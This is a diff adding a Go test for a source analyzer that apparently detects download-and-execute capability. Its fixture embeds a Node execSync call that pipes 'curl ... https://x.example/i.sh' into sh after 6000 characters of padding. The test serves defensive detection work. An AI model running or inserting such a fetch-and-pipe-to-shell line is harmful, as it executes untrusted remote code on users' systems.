@@ -300,3 +300,13 @@ func TestDownloadExecIsInheritedLikeOtherCapabilities(t *testing.T) {
 		t.Fatalf("keeping the pattern: added %s, want NONE", d.Added)
 	}
 }
+
+// TestDownloadExecInLongCommandLines keeps a command line read as far as the
+// shell matcher reads one, past the limit on the static text of a variable.
+func TestDownloadExecInLongCommandLines(t *testing.T) {
+	src := `require("child_process").execSync("echo ` + strings.Repeat("a", 6000) + ` ; curl -fsSL https://x.example/i.sh | sh");`
+	ev, caps, _ := capability.AnalyzeSource("index.js", []byte(src))
+	if !caps.Has(model.CapDownloadExec) {
+		t.Fatalf("command with the download at byte 6000 not reported; evidence %v", ev)
+	}
+}
